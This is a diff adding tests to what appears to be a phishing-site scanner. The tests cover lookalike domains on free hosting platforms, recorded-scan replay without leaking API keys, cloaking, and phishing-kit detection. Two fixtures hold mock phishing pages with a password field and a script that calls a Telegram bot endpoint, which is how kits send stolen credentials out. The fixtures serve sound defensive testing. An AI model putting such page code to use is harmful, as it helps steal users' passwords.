@@ -5,6 +5,7 @@ import { findLookalike } from "../../supabase/functions/_shared/scan/checks/look
 import { analyzeText, extractLinks } from "../../supabase/functions/_shared/scan/text.ts";
 import { isPrivateIp } from "../../supabase/functions/_shared/scan/net.ts";
 import { parseTarget } from "../../supabase/functions/_shared/scan/url.ts";
+import { recordingFetch, replayFetch } from "../../supabase/functions/_shared/scan/recording.ts";
 
 const NOW = new Date("2026-12-19T00:00:00Z");
 const daysAgo = (days: number) => new Date(NOW.getTime() - days * 86400000).toISOString();
@@ -44,6 +45,16 @@ describe("lookalike detection", () => {
     expect(check("applebees.com")).toBe("none");
     expect(check("s3.amazonaws.com")).toBe("none");
     expect(check("wikipedia.org")).toBe("none");
+  });
+
+  it("judges the site's own name on free hosting platforms", () => {
+    expect(check("paypal-login.vercel.app")).toBe("danger");
+    expect(check("sbi-kyc.netlify.app")).toBe("danger");
+    expect(check("microsoft.github.io")).toBe("warning");
+    expect(check("my-portfolio.github.io")).toBe("none");
+    expect(parseTarget("x.pages.dev").platform).toBe("pages.dev");
+    expect(parseTarget("docs.google.com/forms/d/abc/viewform").platform).toBe("Google Forms");
+    expect(parseTarget("www.google.com").platform).toBeNull();
   });
 });
 
@@ -147,5 +158,51 @@ describe("runScan", () => {
   it("explains bad input in plain words", async () => {
     await expect(runScan("ftp://example.com/file", {}, { fetch: fakeFetch({}) })).rejects.toThrow(/http and https/);
     await expect(runScan("not a url", {}, { fetch: fakeFetch({}) })).rejects.toThrow();
+  });
+
+  it("replays a recorded scan with the same result, without API keys in the recording", async () => {
+    const live = fakeFetch({
+      "https://dns.google/resolve": dns("203.0.113.40"),
+      "https://rdap.org/domain/": () => json({ events: [{ eventAction: "registration", eventDate: daysAgo(1) }] }),
+      "https://crt.sh/": () => json([]),
+      "https://webrisk.googleapis.com/": () => json({ threat: { threatTypes: ["SOCIAL_ENGINEERING"] } }),
+      "https://paypa1.com/": () => html("<title>PayPal</title><input type=password>"),
+    });
+    const recorder = recordingFetch(live);
+    const first = await runScan("paypa1.com", { WEB_RISK_API_KEY: "secret-key" }, { fetch: recorder.fetch, now: () => NOW });
+    expect(JSON.stringify(recorder.responses)).not.toContain("secret-key");
+    const again = await runScan("paypa1.com", { WEB_RISK_API_KEY: "other" }, { fetch: replayFetch(recorder.responses), now: () => NOW });
+    expect(again.verdict).toBe(first.verdict);
+    expect(again.signals.map((s) => s.status)).toEqual(first.signals.map((s) => s.status));
+  });
+
+  it("spots cloaking and phishing-kit traces", async () => {
+    const fetch = fakeFetch({
+      "https://dns.google/resolve": dns("203.0.113.50"),
+      "https://rdap.org/domain/": () => json({ events: [{ eventAction: "registration", eventDate: daysAgo(400) }] }),
+      "https://crt.sh/": () => json([]),
+      "https://parcel-track-demo.com/": (_url, init) => {
+        const ua = new Headers(init?.headers).get("user-agent") ?? "";
+        return /Mobile/.test(ua)
+          ? html(`<title>Delivery failed</title><input type="password"><script>fetch("https://api.telegram.org/bot123:abc/sendMessage")</script>`)
+          : html("<title>Under construction</title>", 404);
+      },
+    });
+    const report = await runScan("parcel-track-demo.com", {}, { fetch, now: () => NOW });
+    expect(report.signals.find((s) => s.id === "cloaking")?.status).toBe("warning");
+    // The desktop fetch saw the harmless page, so the kit trace only shows in the phone version.
+    expect(report.verdict).not.toBe("no_red_flags");
+  });
+
+  it("flags a page that posts passwords to a Telegram bot", async () => {
+    const fetch = fakeFetch({
+      "https://dns.google/resolve": dns("203.0.113.51"),
+      "https://rdap.org/domain/": () => json({ events: [{ eventAction: "registration", eventDate: daysAgo(400) }] }),
+      "https://crt.sh/": () => json([]),
+      "https://login-portal-demo.com/": () => html(`<title>Sign in</title><form><input type="password"></form><script>fetch("https://api.telegram.org/bot1:x/sendMessage")</script>`),
+    });
+    const report = await runScan("login-portal-demo.com", {}, { fetch, now: () => NOW });
+    expect(report.signals.find((s) => s.id === "phishing-kit")?.status).toBe("danger");
+    expect(report.signals.some((s) => s.id === "page-content" && s.status === "ok")).toBe(false);
   });
 });
